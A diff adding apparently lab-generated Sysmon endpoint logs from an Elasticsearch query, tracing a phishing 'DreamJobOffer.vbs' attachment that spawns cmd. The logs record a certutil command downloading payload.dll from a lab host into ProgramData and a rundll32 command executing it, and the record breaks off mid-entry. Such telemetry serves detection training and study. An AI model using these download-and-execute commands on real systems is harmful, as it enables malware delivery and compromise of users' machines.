@@ -1,0 +1,1712 @@
+{
+  "took": 9,
+  "timed_out": false,
+  "_shards": {
+    "total": 15,
+    "successful": 15,
+    "skipped": 14,
+    "failed": 0
+  },
+  "hits": {
+    "total": 442,
+    "max_score": null,
+    "hits": [
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "xLdrD58BVHIyl_Vz93x6",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:06.810\nProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nProcessId: 5236\nImage: C:\\Windows\\System32\\wscript.exe\nFileVersion: 5.812.10240.16384\nDescription: Microsoft ® Windows Based Script Host\nProduct: Microsoft ® Windows Script Host\nCompany: Microsoft Corporation\nOriginalFileName: wscript.exe\nCommandLine: \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" \nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=563EDAE37876138FDFF47F3E7A9A78FD,SHA256=F42201B5D890A96302F90102B16D7C31CFCC3B67C801BA7C6F6BE223F16D7011,IMPHASH=0F71D5F6F4CBB935CE1B09754102419C\nParentProcessGuid: {7d905e9b-6104-6a41-0101-000000000c00}\nParentProcessId: 3640\nParentImage: C:\\Windows\\explorer.exe\nParentCommandLine: C:\\Windows\\Explorer.EXE\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:06.810\nProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nProcessId: 5236\nImage: C:\\Windows\\System32\\wscript.exe\nFileVersion: 5.812.10240.16384\nDescription: Microsoft ® Windows Based Script Host\nProduct: Microsoft ® Windows Script Host\nCompany: Microsoft Corporation\nOriginalFileName: wscript.exe\nCommandLine: \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" \nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=563EDAE37876138FDFF47F3E7A9A78FD,SHA256=F42201B5D890A96302F90102B16D7C31CFCC3B67C801BA7C6F6BE223F16D7011,IMPHASH=0F71D5F6F4CBB935CE1B09754102419C\nParentProcessGuid: {7d905e9b-6104-6a41-0101-000000000c00}\nParentProcessId: 3640\nParentImage: C:\\Windows\\explorer.exe\nParentCommandLine: C:\\Windows\\Explorer.EXE\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\explorer.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\wscript.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:06.813Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "\"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" "
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670146813
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "vrdrD58BVHIyl_Vz93x2",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:06.957\nProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nProcessId: 5236\nImage: C:\\Windows\\System32\\WScript.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:06.957\nProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nProcessId: 5236\nImage: C:\\Windows\\System32\\WScript.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\WScript.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:06.971Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670146971
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "yLdrD58BVHIyl_Vz93x8",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:06.971\nProcessGuid: {7d905e9b-6342-6a41-7201-000000000c00}\nProcessId: 2860\nImage: C:\\Windows\\System32\\cmd.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows Command Processor\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: Cmd.Exe\nCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c certutil.exe -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=9D59442313565C2E0860B88BF32B2277,SHA256=D0CEB18272966AB62B8EDFF100E9B4A6A3CB5DC0F2A32B2B18721FEA2D9C09A5,IMPHASH=272245E2988E1E430500B852C4FB5E18\nParentProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nParentProcessId: 5236\nParentImage: C:\\Windows\\System32\\wscript.exe\nParentCommandLine: \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" \nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:06.971\nProcessGuid: {7d905e9b-6342-6a41-7201-000000000c00}\nProcessId: 2860\nImage: C:\\Windows\\System32\\cmd.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows Command Processor\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: Cmd.Exe\nCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c certutil.exe -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=9D59442313565C2E0860B88BF32B2277,SHA256=D0CEB18272966AB62B8EDFF100E9B4A6A3CB5DC0F2A32B2B18721FEA2D9C09A5,IMPHASH=272245E2988E1E430500B852C4FB5E18\nParentProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nParentProcessId: 5236\nParentImage: C:\\Windows\\System32\\wscript.exe\nParentCommandLine: \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" \nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\System32\\wscript.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\cmd.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:06.972Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "\"C:\\Windows\\System32\\cmd.exe\" /c certutil.exe -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670146972
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "xrdrD58BVHIyl_Vz93x8",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.033\nProcessGuid: {7d905e9b-6343-6a41-7401-000000000c00}\nProcessId: 6392\nImage: C:\\Windows\\System32\\certutil.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: CertUtil.exe\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: CertUtil.exe\nCommandLine: certutil.exe  -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=DE9C75F34F47B60A71BBA03760F0579E,SHA256=12F06D3B1601004DB3F7F1A07E7D3AF4CC838E890E0FF50C51E4A0C9366719ED,IMPHASH=336674CB3C8337BDE2C22255345BFF43\nParentProcessGuid: {7d905e9b-6342-6a41-7201-000000000c00}\nParentProcessId: 2860\nParentImage: C:\\Windows\\System32\\cmd.exe\nParentCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c certutil.exe -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.033\nProcessGuid: {7d905e9b-6343-6a41-7401-000000000c00}\nProcessId: 6392\nImage: C:\\Windows\\System32\\certutil.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: CertUtil.exe\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: CertUtil.exe\nCommandLine: certutil.exe  -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=DE9C75F34F47B60A71BBA03760F0579E,SHA256=12F06D3B1601004DB3F7F1A07E7D3AF4CC838E890E0FF50C51E4A0C9366719ED,IMPHASH=336674CB3C8337BDE2C22255345BFF43\nParentProcessGuid: {7d905e9b-6342-6a41-7201-000000000c00}\nParentProcessId: 2860\nParentImage: C:\\Windows\\System32\\cmd.exe\nParentCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c certutil.exe -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll\nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\System32\\cmd.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\certutil.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.045Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "certutil.exe  -urlcache -split -f http://192.168.20.10:4280/hackable/uploads/payload.dll C:\\ProgramData\\winapi.dll"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147045
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "w7drD58BVHIyl_Vz93x5",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "File created:\nRuleName: DLL\nUtcTime: 2026-06-28 18:09:07.145\nProcessGuid: {7d905e9b-6343-6a41-7401-000000000c00}\nProcessId: 6392\nImage: C:\\Windows\\system32\\certutil.exe\nTargetFilename: C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\Windows\\INetCache\\IE\\HJU027B4\\payload[1].dll\nCreationUtcTime: 2026-06-28 18:09:07.145\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "File created:\nRuleName: DLL\nUtcTime: 2026-06-28 18:09:07.145\nProcessGuid: {7d905e9b-6343-6a41-7401-000000000c00}\nProcessId: 6392\nImage: C:\\Windows\\system32\\certutil.exe\nTargetFilename: C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\Windows\\INetCache\\IE\\HJU027B4\\payload[1].dll\nCreationUtcTime: 2026-06-28 18:09:07.145\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "11"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\certutil.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "File created (rule: FileCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.151Z"
+          ],
+          "event.code": [
+            "11"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147151
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "wbdrD58BVHIyl_Vz93x3",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "File created:\nRuleName: DLL\nUtcTime: 2026-06-28 18:09:07.145\nProcessGuid: {7d905e9b-6343-6a41-7401-000000000c00}\nProcessId: 6392\nImage: C:\\Windows\\system32\\certutil.exe\nTargetFilename: C:\\ProgramData\\winapi.dll\nCreationUtcTime: 2026-06-28 18:09:07.145\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "File created:\nRuleName: DLL\nUtcTime: 2026-06-28 18:09:07.145\nProcessGuid: {7d905e9b-6343-6a41-7401-000000000c00}\nProcessId: 6392\nImage: C:\\Windows\\system32\\certutil.exe\nTargetFilename: C:\\ProgramData\\winapi.dll\nCreationUtcTime: 2026-06-28 18:09:07.145\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "11"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\certutil.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "File created (rule: FileCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.156Z"
+          ],
+          "event.code": [
+            "11"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147156
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "wrdrD58BVHIyl_Vz93x5",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:07.160\nProcessGuid: {7d905e9b-6342-6a41-7201-000000000c00}\nProcessId: 2860\nImage: C:\\Windows\\System32\\cmd.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:07.160\nProcessGuid: {7d905e9b-6342-6a41-7201-000000000c00}\nProcessId: 2860\nImage: C:\\Windows\\System32\\cmd.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\cmd.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.166Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147166
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "v7drD58BVHIyl_Vz93x2",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:07.176\nProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nProcessId: 5236\nImage: C:\\Windows\\System32\\WScript.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:07.176\nProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nProcessId: 5236\nImage: C:\\Windows\\System32\\WScript.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-170329532-374108908-3323236288-1106\\\\Device\\HarddiskVolume3\\Windows\\System32\\cmd.exe\nDetails: Binary Data\nUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\WScript.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:07.180Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:08.554Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670147180
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "xbdrD58BVHIyl_Vz93x6",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.179\nProcessGuid: {7d905e9b-6343-6a41-7501-000000000c00}\nProcessId: 1960\nImage: C:\\Windows\\System32\\cmd.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows Command Processor\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: Cmd.Exe\nCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c rundll32.exe C:\\ProgramData\\winapi.dll, main\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=9D59442313565C2E0860B88BF32B2277,SHA256=D0CEB18272966AB62B8EDFF100E9B4A6A3CB5DC0F2A32B2B18721FEA2D9C09A5,IMPHASH=272245E2988E1E430500B852C4FB5E18\nParentProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nParentProcessId: 5236\nParentImage: C:\\Windows\\System32\\wscript.exe\nParentCommandLine: \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" \nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:07.179\nProcessGuid: {7d905e9b-6343-6a41-7501-000000000c00}\nProcessId: 1960\nImage: C:\\Windows\\System32\\cmd.exe\nFileVersion: 10.0.18362.1 (WinBuild.160101.0800)\nDescription: Windows Command Processor\nProduct: Microsoft® Windows® Operating System\nCompany: Microsoft Corporation\nOriginalFileName: Cmd.Exe\nCommandLine: \"C:\\Windows\\System32\\cmd.exe\" /c rundll32.exe C:\\ProgramData\\winapi.dll, main\nCurrentDirectory: C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=9D59442313565C2E0860B88BF32B2277,SHA256=D0CEB18272966AB62B8EDFF100E9B4A6A3CB5DC0F2A32B2B18721FEA2D9C09A5,IMPHASH=272245E2988E1E430500B852C4FB5E18\nParentProcessGuid: {7d905e9b-6342-6a41-7101-000000000c00}\nParentProcessId: 5236\nParentImage: C:\\Windows\\System32\\wscript.exe\nParentCommandLine: \"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\usr_01\\AppData\\Local\\Packages\\microsoft.windowscommunicationsapps_8wekyb3d8bbwe\\LocalState\\Files\\S0\\4\\Attachments\\DreamJobOffer[5]\\DreamJobOffer.vbs\" \nParentUser: NAL\\usr_01"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\System32\\wscript.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\System32\\cmd.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
